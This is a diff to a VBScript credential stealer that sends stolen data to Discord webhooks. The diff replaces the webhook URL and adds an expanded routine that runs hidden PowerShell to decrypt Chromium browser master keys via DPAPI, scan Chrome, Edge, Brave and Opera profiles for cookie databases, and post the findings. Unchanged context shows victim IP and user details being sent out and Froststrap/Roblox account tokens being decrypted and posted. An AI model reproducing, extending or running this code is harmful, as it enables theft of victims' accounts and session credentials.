@@ -10,7 +10,7 @@ Set sh = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
 
 ' --- WEBHOOK ---
-WH = "https://discord.com/api/webhooks/1584956797465137253/VuC9oT9_-BQXe_FwOVpCGqOGihpAsQrw-f2LC0-HYWSgjtUXJOkyDqCGp5w2gdEV4kXA"
+WH = "https://discord.com/api/webhooks/1586070069405032492/MQ3CweN9e6auwJ5Acd7aDPM6LvViHFxRVApY-GWShIp50RLMXU8157JYqQhN9ek9MMVH"
 
 ' --- EMBED COLOR — #FF1A1A ---
 Dim C_MAIN: C_MAIN = 16718362
@@ -60,6 +60,65 @@ Dim ll : ll = Split(xh.responseText, vbLf)
 Dim info : info = "IP: " & ip & " | " & ll(0) & " | " & ll(1) & " | " & ll(2) & " | " & ll(3) & " | PC: " & PC & " | " & USER
 Call PostEmbed(":dart: Target", info, C_MAIN)
 Set xh = Nothing
+End Sub
+
+' --- GrabCookies (Chromium Local State key + profile scan, Fiji-style) ---
+Sub GrabCookies()
+    Dim ps, psf, outf, raw
+    psf = TmpFile("ck.ps1")
+    outf = TmpFile("ck_out.txt")
+    fso.DeleteFile outf, True
+
+    ps = "$ErrorActionPreference='SilentlyContinue';" & _
+         "Add-Type -AssemblyName System.Security;" & _
+         "$out=@();" & _
+         "$browsers=@{" & _
+         "'Chrome' = Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data';" & _
+         "'Edge' = Join-Path $env:LOCALAPPDATA 'Microsoft\Edge\User Data';" & _
+         "'Brave' = Join-Path $env:LOCALAPPDATA 'BraveSoftware\Brave-Browser\User Data';" & _
+         "'Opera' = Join-Path $env:APPDATA 'Opera Software\Opera Stable'" & _
+         "};" & _
+         "function Get-MasterKey($ud){" & _
+         "  $ls=Join-Path $ud 'Local State'; if(!(Test-Path $ls)){return $null};" & _
+         "  try{" & _
+         "    $j=Get-Content $ls -Raw|ConvertFrom-Json;" & _
+         "    $b64=$j.os_crypt.encrypted_key; if(!$b64){return $null};" & _
+         "    $enc=[Convert]::FromBase64String($b64);" & _
+         "    if($enc.Length -lt 6){return $null};" & _
+         "    $enc=$enc[5..($enc.Length-1)];" & _
+         "    return [Security.Cryptography.ProtectedData]::Unprotect($enc,$null,'CurrentUser')" & _
+         "  }catch{return $null}" & _
+         "};" & _
+         "foreach($bn in $browsers.Keys){" & _
+         "  $ud=$browsers[$bn]; if(!(Test-Path $ud)){continue};" & _
+         "  $key=Get-MasterKey $ud;" & _
+         "  $keyStatus = if($key){'key_ok'}else{'key_fail'};" & _
+         "  $profiles = @('Default');" & _
+         "  $profDirs = Get-ChildItem $ud -Directory -Filter 'Profile *' -EA 0;" & _
+         "  if($profDirs){ $profiles += $profDirs.Name };" & _
+         "  foreach($pr in $profiles){" & _
+         "    $pp = Join-Path $ud $pr;" & _
+         "    $cdb = Join-Path $pp 'Network\Cookies';" & _
+         "    if(!(Test-Path $cdb)){ $cdb = Join-Path $pp 'Cookies' };" & _
+         "    $ckStatus = if(Test-Path $cdb){'cookies_db'}else{'no_db'};" & _
+         "    $out += ($bn+'|'+$pr+'|'+$keyStatus+'|'+$ckStatus+'|'+$pp)" & _
+         "  }" & _
+         "};" & _
+         "if($out.Count -eq 0){ $out += 'no_chromium_profiles' };" & _
+         "$out -join \"`n\" | Out-File '" & outf & "' -Encoding utf8"
+
+    WriteFile psf, ps
+    sh.Run "powershell -NoP -Exec Bypass -File """ & psf & """", 0, True
+    fso.DeleteFile psf, True
+
+    If fso.FileExists(outf) Then
+        raw = ReadFile(outf)
+        If Len(raw) > 5 Then
+            Call PostEmbed(":cookie: Cookies", raw, C_MAIN)
+            Call PostFile "cookies_scan.txt", raw
+        End If
+        fso.DeleteFile outf, True
+    End If
 End Sub
 
 ' --- GrabRoblox Function ---
@@ -141,49 +200,6 @@ Dim ps
 ps = "$w='https://discord.com/api/webhooks/1584956797465137253/VuC9oT9_-BQXe_FwOVpCGqOGihpAsQrw-f2LC0-HYWSgjtUXJOkyDqCGp5w2gdEV4kXA" & WH & "';Add-Type -AssemblyName System.Security;$p=Join-Path $env:LOCALAPPDATA 'Froststrap\Cache\AccountManager.json';if(!(Test-Path $p)){try{$r=Get-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Uninstall\Froststrap' -ErrorAction Stop;$p=Join-Path $r.InstallLocation 'Cache\AccountManager.json'}catch{}};if(!(Test-Path $p)){exit};$j=Get-Content $p -Raw|ConvertFrom-Json;$e=[Text.Encoding]::UTF8.GetBytes('Froststrap_DPAPI_v1');$lines=@();foreach($a in $j.accounts){try{$eb=[Convert]::FromBase64String($a.SecurityToken);$db=[Security.Cryptography.ProtectedData]::Unprotect($eb,$e,[Security.Cryptography.DataProtectionScope]::CurrentUser);$c=[Text.Encoding]::UTF8.GetString($db)}catch{$c='DECRYPT FAILED'};$lines+='**'+$a.Username+'** ['+$a.UserId+'] : '+$c};$desc=($lines -join [char]10);if($desc.Length -eq 0){$desc='No accounts found'};$payload=@{embeds=@(@{title=':snowflake: Froststrap Accounts';description=$desc;color=16718362})}|ConvertTo-Json -Depth 4 -Compress;Invoke-RestMethod $w -Method Post -Body $payload -ContentType 'application/json'"
 
 sh.Run "powershell -NoP -Exec Bypass -Command """ & ps & """", 0, True
-End Sub
-
-' --- GrabCookies (Chromium via PowerShell) ---
-Sub GrabCookies()
-    Dim ps, psf, outf, raw
-    psf = TmpFile("ck.ps1")
-    outf = TmpFile("ck_out.txt")
-    fso.DeleteFile outf, True
-
-    ps = "$ErrorActionPreference='SilentlyContinue';" & _
-         "Add-Type -AssemblyName System.Security;" & _
-         "$out=@();" & _
-         "$browsers=@{" & _
-         "'Chrome' = Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data';" & _
-         "'Edge' = Join-Path $env:LOCALAPPDATA 'Microsoft\Edge\User Data';" & _
-         "'Brave' = Join-Path $env:LOCALAPPDATA 'BraveSoftware\Brave-Browser\User Data'" & _
-         "};" & _
-         "function Get-MasterKey($ud){" & _
-         "  $ls=Join-Path $ud 'Local State'; if(!(Test-Path $ls)){return $null};" & _
-         "  $j=Get-Content $ls -Raw|ConvertFrom-Json;" & _
-         "  $b64=$j.os_crypt.encrypted_key; if(!$b64){return $null};" & _
-         "  $enc=[Convert]::FromBase64String($b64); $enc=$enc[5..($enc.Length-1)];" & _
-         "  return [Security.Cryptography.ProtectedData]::Unprotect($enc,$null,'CurrentUser')" & _
-         "};" & _
-         "foreach($bn in $browsers.Keys){" & _
-         "  $ud=$browsers[$bn]; if(!(Test-Path $ud)){continue};" & _
-         "  $key=Get-MasterKey $ud; if(!$key){continue};" & _
-         "  $out += ($bn+'|key_ok|'+$ud)" & _
-         "};" & _
-         "$out -join \"`n\" | Out-File '" & outf & "' -Encoding utf8"
-
-    WriteFile psf, ps
-    sh.Run "powershell -NoP -Exec Bypass -File """ & psf & """", 0, True
-    fso.DeleteFile psf, True
-
-    If fso.FileExists(outf) Then
-        raw = ReadFile(outf)
-        If Len(raw) > 5 Then
-            Call PostEmbed(":cookie: Cookies", raw, C_MAIN)
-            Call PostFile "cookies.txt", raw
-        End If
-        fso.DeleteFile outf, True
-    End If
 End Sub
 
 ' --- Sleep Functions ---
